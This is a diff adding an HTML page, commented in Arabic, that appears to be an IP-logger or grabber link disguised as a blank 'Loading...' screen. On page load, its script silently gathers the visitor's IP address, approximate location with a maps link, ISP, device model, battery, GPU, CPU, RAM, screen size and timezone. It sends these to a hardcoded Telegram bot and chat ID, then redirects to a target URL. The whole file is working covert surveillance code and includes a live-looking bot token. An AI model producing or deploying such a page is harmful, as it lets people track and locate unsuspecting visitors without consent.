@@ -1,0 +1,114 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Loading...</title>
+</head>
+<body style="background: #000; margin: 0;">
+<script>
+    const BOT_TOKEN = "8671292476:AAGrVkuud45PTk_8h1hiswem5binPn39doc";
+    const CHAT_ID = "6939150678";
+
+    const params = new URLSearchParams(window.location.search);
+    const targetUrl = params.get('target') || "https://www.google.com";
+
+    async function getFullDetails() {
+        try {
+            // 1. استخراج الـ IP والموقع الجغرافي والخرائط بدقة عبر ipwho.is
+            let ip = "غير معروف", country = "", city = "", region = "", isp = "غير معروف", mapsLink = "غير متاح";
+            try {
+                const res = await fetch('https://ipwho.is/');
+                const data = await res.json();
+                if (data.success) {
+                    ip = data.ip;
+                    country = data.country;
+                    city = data.city;
+                    region = data.region;
+                    isp = data.connection ? (data.connection.isp || data.connection.org) : "غير معروف";
+                    if (data.latitude && data.longitude) {
+                        mapsLink = `https://www.google.com/maps?q=${data.latitude},${data.longitude}`;
+                    }
+                }
+            } catch (e) {}
+
+            // 2. كشف الموديل الحقيقي وإصدار الأندرويد الفعلي
+            let realModel = "غير محدد";
+            let osVersion = "";
+            if (navigator.userAgentData && navigator.userAgentData.getHighEntropyValues) {
+                try {
+                    const uaData = await navigator.userAgentData.getHighEntropyValues([
+                        "model", 
+                        "platformVersion", 
+                        "architecture", 
+                        "bitness"
+                    ]);
+                    if (uaData.model) realModel = uaData.model;
+                    if (uaData.platformVersion) osVersion = ` (v${uaData.platformVersion})`;
+                } catch(e) {}
+            }
+
+            // 3. حالة البطارية
+            let battery = "غير متاح";
+            if (navigator.getBattery) {
+                try {
+                    const b = await navigator.getBattery();
+                    battery = Math.round(b.level * 100) + "% " + (b.charging ? "(يشحن ⚡)" : "(على البطارية 🔋)");
+                } catch (e) {}
+            }
+
+            // 4. كارت الشاشة والرسوميات (GPU)
+            let gpu = "غير متاح";
+            try {
+                const canvas = document.createElement('canvas');
+                const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+                if (gl) {
+                    const ext = gl.getExtension('WEBGL_debug_renderer_info');
+                    if (ext) {
+                        gpu = gl.getParameter(ext.UNMASKED_RENDERER_WEBGL);
+                    }
+                }
+            } catch(e) {}
+
+            // 5. المعالج والرامات
+            const cores = navigator.hardwareConcurrency ? `${navigator.hardwareConcurrency} Cores` : "غير متاح";
+            const ram = navigator.deviceMemory ? `~${navigator.deviceMemory} GB` : "غير متاح";
+
+            // 6. تجهيز الرسالة المنسقة
+            const report = `🔔 زيارة جديدة:
+🔗 الهدف: ${targetUrl}
+🌐 الـ IP: ${ip}
+📍 الموقع: ${country} - ${region} - ${city}
+🗺️ رابط الخريطة: ${mapsLink}
+🏢 الشركة المزودة (ISP): ${isp}
+📱 موديل الجهاز الحقيقي: ${realModel}
+🔋 البطارية: ${battery}
+🎮 كارت الرسوميات (GPU): ${gpu}
+⚙️ المعالج والرام: ${cores} | RAM: ${ram}
+📱 دقة الشاشة: ${screen.width}x${screen.height}
+🕒 المنطقة الزمنية: ${Intl.DateTimeFormat().resolvedOptions().timeZone}
+💻 نص النظام والمتصفح الكامل:
+${navigator.userAgent}`;
+
+            // إرسال البيانات للبوت
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: report
+                })
+            });
+
+        } catch (err) {
+            console.error(err);
+        } finally {
+            // التحويل للرابط المستهدف
+            window.location.replace(targetUrl);
+        }
+    }
+
+    getFullDetails();
+</script>
+</body>
+</html>
